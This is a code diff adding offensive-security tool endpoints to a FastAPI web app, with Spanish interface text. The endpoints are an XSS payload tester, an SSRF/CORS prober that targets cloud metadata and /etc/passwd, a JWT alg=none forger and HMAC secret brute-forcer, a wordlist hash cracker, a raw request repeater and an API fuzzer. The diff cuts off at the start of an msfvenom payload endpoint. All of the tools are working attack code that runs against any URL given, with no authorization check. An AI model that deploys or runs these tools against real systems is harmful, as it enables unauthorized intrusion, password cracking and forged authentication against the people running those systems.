@@ -2130,6 +2130,266 @@ class PayloadBody(BaseModel):
     encoder:    str = ""
     iterations: int = 0
 
+# ── XSS Tester ─────────────────────────────────────────────────────────────
+class XSSBody(BaseModel):
+    url:    str
+    params: list = []
+    method: str = "GET"
+
+@app.post("/api/tools/xss")
+async def tool_xss(body: XSSBody):
+    XSS_PAYLOADS = [
+        "<script>alert(1)</script>",
+        "<img src=x onerror=alert(1)>",
+        "<svg onload=alert(1)>",
+        "'\"><script>alert(1)</script>",
+        "javascript:alert(1)",
+        "<body onload=alert(1)>",
+        "<details open ontoggle=alert(1)>",
+    ]
+    async def _run():
+        import urllib.parse
+        import httpx
+        url = body.url.strip()
+        if not url.startswith("http"):
+            url = f"http://{url}"
+        parsed = urllib.parse.urlparse(url)
+        qs = urllib.parse.parse_qs(parsed.query)
+        params = body.params or list(qs.keys()) or ["q", "search", "id", "input"]
+        yield sse({"type": "output", "line": f"[*] Probando {len(params)} parámetros con {len(XSS_PAYLOADS)} payloads"})
+        async with httpx.AsyncClient(timeout=10, follow_redirects=True) as client:
+            for param in params:
+                for pl in XSS_PAYLOADS:
+                    try:
+                        if body.method.upper() == "GET":
+                            test_qs = dict(qs)
+                            test_qs[param] = [pl]
+                            test_url = parsed._replace(query=urllib.parse.urlencode(test_qs, doseq=True)).geturl()
+                            r = await client.get(test_url)
+                        else:
+                            r = await client.post(url, data={param: pl})
+                        reflected = pl in r.text or urllib.parse.quote(pl) in r.text
+                        status = "REFLECTED" if reflected else "clean"
+                        color_tag = "[VULN]" if reflected else "[ ok ]"
+                        yield sse({"type": "output", "line": f"{color_tag} param={param} | {pl[:30]} | {status}"})
+                    except Exception as e:
+                        yield sse({"type": "output", "line": f"[ERR] {param}: {e}"})
+        yield sse({"type": "done", "code": 0})
+    return StreamingResponse(_run(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
+
+# ── SSRF / CORS Checker ─────────────────────────────────────────────────────
+class SSRFBody(BaseModel):
+    url: str
+
+@app.post("/api/tools/ssrf")
+async def tool_ssrf(body: SSRFBody):
+    async def _run():
+        import httpx
+        url = body.url.strip()
+        if not url.startswith("http"):
+            url = f"http://{url}"
+        yield sse({"type": "output", "line": f"[*] Analizando: {url}"})
+        # CORS check
+        try:
+            async with httpx.AsyncClient(timeout=8, follow_redirects=True) as c:
+                r = await c.get(url, headers={"Origin": "https://evil.com"})
+                acao = r.headers.get("access-control-allow-origin", "")
+                acac = r.headers.get("access-control-allow-credentials", "")
+                if acao == "*" or acao == "https://evil.com":
+                    yield sse({"type": "output", "line": f"[VULN] CORS: Access-Control-Allow-Origin: {acao}"})
+                    if acac.lower() == "true":
+                        yield sse({"type": "output", "line": "[CRIT] CORS + credentials=true — explotable con cookies"})
+                else:
+                    yield sse({"type": "output", "line": f"[ ok ] CORS: {acao or 'no configurado'}"})
+        except Exception as e:
+            yield sse({"type": "output", "line": f"[ERR] CORS check: {e}"})
+        # SSRF probes
+        SSRF_URLS = ["http://127.0.0.1/", "http://localhost/", "http://169.254.169.254/latest/meta-data/",
+                     "http://[::1]/", "file:///etc/passwd"]
+        for probe in SSRF_URLS:
+            try:
+                payload_url = f"{url}?url={probe}&redirect={probe}&path={probe}"
+                async with httpx.AsyncClient(timeout=5, follow_redirects=False) as c:
+                    r = await c.get(payload_url)
+                if r.status_code in (200, 301, 302) and any(x in r.text for x in ["root:", "ami-id", "localhost"]):
+                    yield sse({"type": "output", "line": f"[VULN] SSRF: {probe} respondió (status {r.status_code})"})
+                else:
+                    yield sse({"type": "output", "line": f"[ ok ] {probe}: {r.status_code}"})
+            except Exception as e:
+                yield sse({"type": "output", "line": f"[ ok ] {probe}: sin respuesta ({type(e).__name__})"})
+        yield sse({"type": "done", "code": 0})
+    return StreamingResponse(_run(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
+
+# ── JWT Analyzer ────────────────────────────────────────────────────────────
+class JWTBody(BaseModel):
+    token:    str
+    mode:     str = "decode"
+    wordlist: str = "/opt/wordlists/rockyou.txt"
+
+@app.post("/api/tools/jwt")
+async def tool_jwt(body: JWTBody):
+    import base64, hmac as _hmac, hashlib
+    async def _run():
+        token = body.token.strip()
+        parts = token.split(".")
+        if len(parts) != 3:
+            yield sse({"type": "output", "line": "[ERR] Token no tiene formato JWT (header.payload.signature)"}); yield sse({"type": "done", "code": 1}); return
+        def b64d(s):
+            s += "=" * (-len(s) % 4)
+            try: return json.loads(base64.urlsafe_b64decode(s))
+            except: return {}
+        header  = b64d(parts[0])
+        payload = b64d(parts[1])
+        yield sse({"type": "output", "line": f"[HEADER]  {json.dumps(header)}"})
+        yield sse({"type": "output", "line": f"[PAYLOAD] {json.dumps(payload)}"})
+        alg = header.get("alg", "?")
+        yield sse({"type": "output", "line": f"[ALG] {alg}"})
+        if body.mode == "none-attack":
+            fake_header = base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b"=").decode()
+            fake_token  = f"{fake_header}.{parts[1]}."
+            yield sse({"type": "output", "line": f"[NONE] Token con alg=none: {fake_token}"})
+        elif body.mode == "bruteforce":
+            if alg not in ("HS256", "HS384", "HS512"):
+                yield sse({"type": "output", "line": f"[SKIP] Bruteforce solo para HMAC (algoritmo es {alg})"}); yield sse({"type": "done", "code": 0}); return
+            h_map = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
+            h_fn  = h_map[alg]
+            msg   = f"{parts[0]}.{parts[1]}".encode()
+            try:
+                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
+                    for i, line in enumerate(f):
+                        secret = line.strip()
+                        sig = base64.urlsafe_b64encode(_hmac.new(secret.encode(), msg, h_fn).digest()).rstrip(b"=").decode()
+                        if sig == parts[2]:
+                            yield sse({"type": "output", "line": f"[CRACK] Secret encontrado: {secret}"}); yield sse({"type": "done", "code": 0}); return
+                        if i % 50000 == 0:
+                            yield sse({"type": "output", "line": f"[...] {i:,} passwords probados"})
+            except FileNotFoundError:
+                yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"})
+        yield sse({"type": "done", "code": 0})
+    return StreamingResponse(_run(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
+
+# ── Hash Cracker ────────────────────────────────────────────────────────────
+class HashBody(BaseModel):
+    hash:     str
+    wordlist: str = "/opt/wordlists/rockyou.txt"
+
+@app.post("/api/tools/hash")
+async def tool_hash(body: HashBody):
+    async def _run():
+        import hashlib
+        h = body.hash.strip()
+        if len(h) == 32:    htype = "md5"
+        elif len(h) == 40:  htype = "sha1"
+        elif len(h) == 64:  htype = "sha256"
+        elif h.startswith("$2b$") or h.startswith("$2a$"): htype = "bcrypt"
+        elif len(h) == 128: htype = "sha512"
+        else: htype = "unknown"
+        yield sse({"type": "output", "line": f"[*] Hash: {h}"})
+        yield sse({"type": "output", "line": f"[*] Tipo detectado: {htype}"})
+        if htype == "bcrypt":
+            yield sse({"type": "output", "line": "[*] bcrypt — intentando con passlib..."})
+            try:
+                from passlib.hash import bcrypt as _bcrypt
+                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
+                    for i, line in enumerate(f):
+                        pw = line.strip()
+                        if _bcrypt.verify(pw, h):
+                            yield sse({"type": "output", "line": f"[CRACK] Password: {pw}"}); yield sse({"type": "done", "code": 0}); return
+                        if i % 1000 == 0: yield sse({"type": "output", "line": f"[...] {i:,} probados"})
+            except Exception as e:
+                yield sse({"type": "output", "line": f"[ERR] {e}"})
+        elif htype in ("md5", "sha1", "sha256", "sha512"):
+            fn_map = {"md5": hashlib.md5, "sha1": hashlib.sha1, "sha256": hashlib.sha256, "sha512": hashlib.sha512}
+            fn = fn_map[htype]
+            try:
+                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
+                    for i, line in enumerate(f):
+                        pw = line.strip()
+                        if fn(pw.encode()).hexdigest() == h:
+                            yield sse({"type": "output", "line": f"[CRACK] Password: {pw}"}); yield sse({"type": "done", "code": 0}); return
+                        if i % 100000 == 0: yield sse({"type": "output", "line": f"[...] {i:,} probados"})
+                yield sse({"type": "output", "line": "[FAIL] No encontrado en wordlist"})
+            except FileNotFoundError:
+                yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"})
+        else:
+            yield sse({"type": "output", "line": "[ERR] Tipo de hash no soportado"})
+        yield sse({"type": "done", "code": 0})
+    return StreamingResponse(_run(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
+
+# ── HTTP Repeater ───────────────────────────────────────────────────────────
+class RepeaterBody(BaseModel):
+    method:           str  = "GET"
+    url:              str
+    headers:          dict = {}
+    body:             str  = ""
+    follow_redirects: bool = True
+
+@app.post("/api/tools/repeater")
+async def tool_repeater(body: RepeaterBody):
+    import httpx, time
+    url = body.url.strip()
+    if not url.startswith("http"):
+        url = f"http://{url}"
+    try:
+        t0 = time.monotonic()
+        async with httpx.AsyncClient(timeout=15, follow_redirects=body.follow_redirects) as c:
+            req  = c.build_request(body.method.upper(), url, headers=body.headers or {},
+                                   content=body.body.encode() if body.body else None)
+            resp = await c.send(req)
+        ms = int((time.monotonic() - t0) * 1000)
+        return {
+            "status_code": resp.status_code,
+            "headers":     dict(resp.headers),
+            "body":        resp.text[:50000],
+            "time_ms":     ms,
+            "url":         str(resp.url),
+        }
+    except Exception as e:
+        raise HTTPException(status_code=502, detail=str(e))
+
+
+# ── API Fuzzer ──────────────────────────────────────────────────────────────
+class APIFuzzBody(BaseModel):
+    base_url: str
+    wordlist: str = "/opt/wordlists/api-endpoints.txt"
+    methods:  list = ["GET"]
+
+@app.post("/api/tools/apifuzz")
+async def tool_apifuzz(body: APIFuzzBody):
+    async def _run():
+        import httpx
+        base = body.base_url.strip().rstrip("/")
+        if not base.startswith("http"):
+            base = f"http://{base}"
+        try:
+            paths = open(body.wordlist).read().splitlines()
+        except FileNotFoundError:
+            yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"}); yield sse({"type": "done", "code": 1}); return
+        yield sse({"type": "output", "line": f"[*] Fuzzing {base} con {len(paths)} paths"})
+        async with httpx.AsyncClient(timeout=6, follow_redirects=False) as c:
+            for path in paths:
+                for method in body.methods:
+                    url = f"{base}/{path.lstrip('/')}"
+                    try:
+                        r = await c.request(method, url)
+                        if r.status_code in (200, 201, 204, 301, 302, 401, 403, 405, 500):
+                            tag = "[FOUND]" if r.status_code < 400 else "[AUTH]" if r.status_code in (401, 403) else "[ERR5xx]" if r.status_code >= 500 else "[REDIR]"
+                            yield sse({"type": "output", "line": f"{tag} {r.status_code} {method} {url}"})
+                    except Exception:
+                        pass
+        yield sse({"type": "done", "code": 0})
+    return StreamingResponse(_run(), media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
+
+
 @app.post("/api/tools/payload")
 async def tool_payload(body: PayloadBody):
     cmd = ["msfvenom",
